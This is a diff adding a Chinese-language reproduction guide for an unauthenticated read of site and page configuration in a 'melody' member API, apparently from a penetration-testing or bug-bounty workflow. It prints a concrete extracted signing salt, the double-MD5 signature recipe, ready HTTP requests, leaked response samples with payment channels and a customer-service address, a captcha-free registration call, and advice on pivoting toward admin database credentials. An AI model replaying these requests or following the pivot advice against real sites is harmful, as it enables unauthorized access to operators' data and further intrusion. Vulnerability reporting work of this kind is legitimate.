@@ -1,0 +1,72 @@
+# melody 会员面 sysparam/pageconfig 前端签名-only 未授权读（复现手册）
+
+## 一、原理
+会员 API 把"调用方是本站前端"当成"调用方是合法用户"：
+只校验请求头 `x-auth-uu`（任意 UUID）与 `x-auth-sign`，而 sign 的输入
+只有 uuid 与一个硬编码在前端 bundle 的 SALT，服务端不校验任何账号、
+Cookie、Token。签名可离线复刻 → 匿名读配置。
+
+签名算法（前端 getSign）：
+```
+s1   = md5(uuid + SALT).toUpperCase()
+sign = md5(s1).toUpperCase()
+```
+本例 SALT（jsjiami 字符串表 RC4 解码所得，换站必须重抓）：
+```
+9&N4orgck9M!rh2#Wpfyg2Q!teDds8Bl
+```
+
+## 二、请求
+```http
+POST /melody/api/v1/sysparam/list HTTP/1.1
+Host: <HOST>
+Content-Type: application/json
+x-auth-uu: 11111111-1111-1111-1111-111111111111
+x-auth-sign: <MD5(MD5(uuid+SALT).upper()).upper()>
+
+{}
+```
+命中回显：
+```json
+{"code":"12200","msg":"success","data":{
+  "web_name":"<站点名>","site_code":"ag14",
+  "支付通道":["GOPay","OKPay","ToPay","CGPay"],
+  "客服系统":"<IP>:3125","kfkey":"<REDACTED>",
+  "图片/MinIO 域":["fgsas.cn","vipdata.top"]}}
+```
+
+阴性对照（必做，排除统一拦截）：
+| 变体 | 回显 |
+|---|---|
+| 去掉 x-auth-uu | `{"msg":"缺少参数[uu]"}` |
+| 随机错误 sign | `{"msg":"参数校验未通过[err]"}` |
+
+页面配置（同通道、同一签名头）：
+```http
+POST /melody/api/v1/pageconfig/list?isEncrypt=1
+→ 200 {"code":"12200","data":"<base64 全站页面配置>"}   # register_page_config / index_page_config 等
+```
+无验证码自助注册：
+```http
+POST /melody/api/v1/memberuser/register
+{"username":"artx<rand>", ...}   → {"code":"12200"}   # 实测成功
+```
+
+## 三、判据
+1. 200 + `code=12200` + data 内含真实站点/支付/客服配置 → 未授权读成立；
+2. 对照两发分别报"缺少参数[uu]""参数校验未通过[err]" → 证明签名只是前端校验；
+3. 只有签名通过且返回业务数据才算，单看 200 不够（业务错误也 200）。
+
+## 四、能力边界（重要，避免过度定性）
+两个实例（AG49 生产实例、本次白标站）一致结论：
+- 配置里**不含** AK/SK、jdbc、数据库口令等可换取后台的凭据；
+- `/pageconfig/*`、`/sysparam/*` 的写方法均 code 404；`configName/configKey/orderBy/groupName` 注入无真假分叉、无 sleep 延迟；
+- `/melody-admin`、`/admin`、`/manage` 在公网均 400/404。
+=> 定级按**信息泄露 / 未授权读配置**（medium），不要写"垂直越权到后台"。要拿后台应转向管理端集群或对象存储里泄露的管理端 DB 凭据。
+
+## 五、常见失败原因
+1. SALT 随版本变化，必须从当前站的 bundle 重新解出（jsjiami 字符串表 + RC4）；
+2. uuid 需符合 UUID 形态，否则部分实现直接 400；
+3. sign 必须**两次 md5 且都转大写**，顺序错/少一层即"参数校验未通过[err]"；
+4. Content-Type 必须是 application/json，body 至少 `{}`；
+5. 本机有系统代理/TUN 时先 `--noproxy '*'`，代理页会造出假 200。
